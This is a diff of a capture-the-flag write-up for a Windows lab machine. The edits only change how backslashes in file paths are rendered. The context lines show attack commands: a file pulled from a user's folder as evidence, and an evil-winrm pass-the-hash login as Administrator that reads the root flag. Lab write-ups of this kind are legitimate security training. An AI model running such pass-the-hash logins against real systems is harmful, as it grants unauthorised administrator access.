@@ -166,7 +166,7 @@ download_file 'users\svc_canary\AppData\Roaming\Microsoft\Windows\Recent\db.zip.
 strings -el evidence/db.zip.lnk | rg -i 'db\.zip|Operations|Management'
 ```
 
-The shortcut pointed to <code>C:\Users\<wbr>svc_canary\<wbr>Documents\<wbr>Operations\<wbr>Management\<wbr>db.zip</code>. Download and inspect it:
+The shortcut pointed to <code>C:&#92;Users&#92;<wbr>svc_canary&#92;<wbr>Documents&#92;<wbr>Operations&#92;<wbr>Management&#92;<wbr>db.zip</code>. Download and inspect it:
 
 ```bash
 download_file 'users\svc_canary\Documents\Operations\Management\db.zip' evidence/db.zip
@@ -346,7 +346,7 @@ printf 'Administrator NT hash: '; read -rs ADMIN_NT; printf '\n'
 evil-winrm -i "$TARGET_IP" -u Administrator -H "$ADMIN_NT"
 ```
 
-The resulting PowerShell session could read <code>C:\Users\<wbr>Administrator\<wbr>Desktop\<wbr>root.txt</code>. The flag is intentionally omitted.
+The resulting PowerShell session could read <code>C:&#92;Users&#92;<wbr>Administrator&#92;<wbr>Desktop&#92;<wbr>root.txt</code>. The flag is intentionally omitted.
 
 Restore the original retained health-check message and normal time synchronization when finished:
 
